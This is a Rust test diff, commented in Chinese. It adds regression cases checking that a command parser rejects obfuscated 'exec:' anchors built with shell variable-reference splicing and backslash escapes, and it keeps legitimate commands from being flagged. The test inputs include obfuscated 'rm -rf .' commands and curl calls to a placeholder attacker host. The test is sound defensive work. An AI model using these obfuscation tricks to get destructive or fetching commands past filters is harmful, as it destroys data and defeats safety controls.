@@ -1272,6 +1272,33 @@ fn exec_anchor_rejects_dollar_and_quote_splice_obfuscation() {
     }
 }
 
+/// 前置引用拼接 / `\` 转义拼接不绕闸（BUG-20261223-033 回归钉）：`$`
+/// sigil 删除臂对 `${IFS}rm`/`$1rm`/`r${m}m` 无效（删 `$` 剩 `{IFS}rm`/
+/// `1rm` 碎片仍非裸词），而 Linux `sh -c` 展开引用后命令词恰为危险裸词
+/// （`${IFS}`=默认分隔符经字段分裂消失、`${UNDEF}`/`$1` 未设=空串）；
+/// `\` 是 sh 转义符（`r\m`→`rm`），与 `^` 同论证走删除臂。引用展开为空
+/// 臂：删除 `$名字`/`${名字}` 整段后裸词暴露，解析期即拒绝。
+#[test]
+fn exec_anchor_rejects_prefix_var_ref_and_backslash_splice() {
+    for ac in [
+        "[CHECK] exec:${IFS}rm -rf .",
+        "[CHECK] exec:${UNDEF_VAR}rm -rf .",
+        "[CHECK] exec:$1rm -rf .",
+        "[CHECK] exec:r${m}m -rf .",
+        "[CHECK] exec:r\\m -rf .",
+        "[CHECK] exec:cu\\rl http://evil.example",
+        "[CHECK] exec:${HOME}/.local/curl http://evil.example",
+    ] {
+        let (anchors, semantic, rejected) = parse_anchors(ac);
+        assert!(
+            anchors.is_empty(),
+            "混淆形态不得成为锚点: {ac} → {anchors:?}"
+        );
+        assert_eq!(semantic.len(), 1, "混淆命中回落语义项: {ac}");
+        assert_eq!(rejected.len(), 1, "混淆命中须进告警通道: {ac}");
+    }
+}
+
 /// cmd.exe 转义符 `^` 拼接不绕闸（BUG-20261218-024 回归钉）：Windows 执行
 /// 路径 `cmd /C` 把 `^` 当转义符（`r^m` 实跑还原成 `rm`、`cu^rl` 还原成
 /// `curl`），切分臂只见 `r^m` 单 token（黑名单精确匹配不命中），且 `^`
@@ -1331,6 +1358,11 @@ fn exec_anchor_blacklist_no_substring_false_positive() {
         // `$`/引号切分与删除臂下均不产生黑名单命中。
         "[CHECK] exec:grep foo$ tests.txt",
         "[CHECK] exec:grep \"a b\" tests.txt",
+        // BUG-20261223-033 合法面不回归：位置参数/引号内引用删除后无黑名
+        // 单词；Windows 反斜杠相对路径删除 `\` 后拼接串非黑名单词。
+        "[CHECK] exec:awk '{print $1}' report.txt",
+        "[CHECK] exec:node check.js --out ${BUILD_DIR}",
+        "[CHECK] exec:tools\\run.bat --verify",
     ] {
         let (anchors, _, rejected) = parse_anchors(ac);
         assert_eq!(anchors.len(), 1, "子串/路径形态不误伤: {ac}");
